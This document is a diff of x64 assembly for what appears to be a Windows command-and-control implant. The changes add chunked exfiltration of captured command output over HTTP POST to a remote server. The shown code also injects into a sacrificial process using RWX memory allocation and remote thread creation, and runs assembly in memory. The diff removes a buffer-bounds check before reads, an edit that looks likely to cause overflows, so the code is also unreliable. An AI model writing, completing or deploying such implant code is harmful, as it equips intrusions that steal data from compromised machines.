@@ -382,6 +382,7 @@ copy_command:
     call [rbp - 56]
     add rsp, 32
 
+    mov qword ptr [rbp - 304], 0
     mov qword ptr [rbp - 152], 0
 
 read_output_loop:
@@ -390,12 +391,12 @@ read_output_loop:
     xor rdx, rdx
     xor r8, r8
     xor r9, r9
-    sub rsp, 48
+    sub rsp, 56
     lea rax, [rbp - 160]
     mov qword ptr [rsp + 32], rax
     mov qword ptr [rsp + 40], 0
     call [rbp - 712]
-    add rsp, 48
+    add rsp, 56
     test eax, eax
     jz read_done
     cmp dword ptr [rbp - 160], 0
@@ -404,11 +405,7 @@ read_output_loop:
     lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
-    mov rax, 8000
-    sub rax, [rbp - 152]
-    test rax, rax
-    jz read_done
-    mov r8, rax
+    mov r8, 8000
     lea r9, [rbp - 160]
 
     sub rsp, 48
@@ -426,6 +423,7 @@ read_output_loop:
     add [rbp - 152], rax
     cmp qword ptr [rbp - 152], 8000
     jb read_output_loop
+    jmp flush_chunk_http
 
 read_done:
     mov rcx, [rbp - 608]
@@ -454,10 +452,24 @@ cleanup_pipes:
     jmp close_get_request
 
 send_output:
+    mov qword ptr [rbp - 304], 0
     mov rcx, [rbp - 136]
     sub rsp, 32
     call [rbp - 24]
     add rsp, 32
+    jmp open_post_request
+
+flush_chunk_http:
+    mov qword ptr [rbp - 304], 1
+    jmp open_post_request
+
+flush_chunk_remote:
+    mov qword ptr [rbp - 304], 2
+    jmp open_post_request
+
+flush_chunk_asm:
+    mov qword ptr [rbp - 304], 3
+    jmp open_post_request
 
 open_post_request:
     mov eax, 0x54534f50
@@ -520,7 +532,28 @@ close_post_request:
     sub rsp, 32
     call [rbp - 112]
     add rsp, 32
+    cmp qword ptr [rbp - 304], 1
+    je flush_continue_pipes
+    cmp qword ptr [rbp - 304], 2
+    je flush_continue_remote
+    cmp qword ptr [rbp - 304], 3
+    je flush_continue_asm
     jmp close_get_request
+
+flush_continue_pipes:
+    mov qword ptr [rbp - 304], 0
+    mov qword ptr [rbp - 152], 0
+    jmp read_output_loop
+
+flush_continue_remote:
+    mov qword ptr [rbp - 304], 0
+    mov qword ptr [rbp - 152], 0
+    jmp remote_se_read_loop
+
+flush_continue_asm:
+    mov qword ptr [rbp - 304], 0
+    mov qword ptr [rbp - 152], 0
+    jmp read_assembly_output
 
 remote_sacrificial_exec:
     mov rax, [rbp - 152]
@@ -599,10 +632,10 @@ remote_sacrificial_exec:
     xor rdx, rdx
     mov r8, [rbp - 280]
     mov r9, 0x3000
-    sub rsp, 48
+    sub rsp, 40
     mov qword ptr [rsp + 32], 0x40
     call [rbp - 688]
-    add rsp, 48
+    add rsp, 40
     test rax, rax
     jz remote_se_fail_after_cp
 
@@ -612,10 +645,10 @@ remote_sacrificial_exec:
     mov rdx, [rbp - 288]
     mov r8, [rbp - 176]
     mov r9, [rbp - 280]
-    sub rsp, 48
+    sub rsp, 40
     mov qword ptr [rsp + 32], 0
     call [rbp - 696]
-    add rsp, 48
+    add rsp, 40
     test eax, eax
     jz remote_se_fail_after_cp
 
@@ -623,12 +656,12 @@ remote_sacrificial_exec:
     xor rdx, rdx
     xor r8, r8
     mov r9, [rbp - 288]
-    sub rsp, 64
+    sub rsp, 56
     mov qword ptr [rsp + 32], 0
     mov qword ptr [rsp + 40], 0
     mov qword ptr [rsp + 48], 0
     call [rbp - 704]
-    add rsp, 64
+    add rsp, 56
     test rax, rax
     jz remote_se_fail_after_cp
 
@@ -653,12 +686,12 @@ remote_se_read_loop:
     xor rdx, rdx
     xor r8, r8
     xor r9, r9
-    sub rsp, 48
+    sub rsp, 56
     lea rax, [rbp - 160]
     mov qword ptr [rsp + 32], rax
     mov qword ptr [rsp + 40], 0
     call [rbp - 712]
-    add rsp, 48
+    add rsp, 56
     test eax, eax
     jz remote_se_read_done
     cmp dword ptr [rbp - 160], 0
@@ -667,11 +700,7 @@ remote_se_read_loop:
     lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
-    mov rax, 8000
-    sub rax, [rbp - 152]
-    test rax, rax
-    jz remote_se_read_done
-    mov r8, rax
+    mov r8, 8000
     lea r9, [rbp - 160]
     sub rsp, 48
     mov qword ptr [rsp + 32], 0
@@ -685,6 +714,7 @@ remote_se_read_loop:
     add [rbp - 152], rax
     cmp qword ptr [rbp - 152], 8000
     jb remote_se_read_loop
+    jmp flush_chunk_remote
 
 remote_se_read_done:
     mov rcx, [rbp - 608]
@@ -715,6 +745,7 @@ remote_se_read_done:
     call [rbp - 192]
     add rsp, 32
 
+    mov qword ptr [rbp - 304], 0
     jmp open_post_request
 
 remote_se_fail_cp:
@@ -952,11 +983,7 @@ read_assembly_output:
     lea rdx, [rbp - 12192]
     add rdx, [rbp - 152]
     mov rcx, [rbp - 136]
-    mov rax, 8000
-    sub rax, [rbp - 152]
-    test rax, rax
-    jz assembly_read_done
-    mov r8, rax
+    mov r8, 8000
     lea r9, [rbp - 160]
     sub rsp, 48
     mov qword ptr [rsp + 32], 0
@@ -970,6 +997,7 @@ read_assembly_output:
     add [rbp - 152], rax
     cmp qword ptr [rbp - 152], 8000
     jb read_assembly_output
+    jmp flush_chunk_asm
 
 assembly_read_done:
     mov rcx, [rbp - 136]
@@ -984,6 +1012,7 @@ assembly_read_done:
     call [rbp - 192]
     add rsp, 32
 
+    mov qword ptr [rbp - 304], 0
     jmp open_post_request
 
 assembly_free_bail:
@@ -996,6 +1025,7 @@ assembly_free_bail:
     jmp close_get_request
 
 close_get_request:
+    mov qword ptr [rbp - 304], 0
     mov rcx, [rbp - 120]
     test rcx, rcx
     jz close_connect
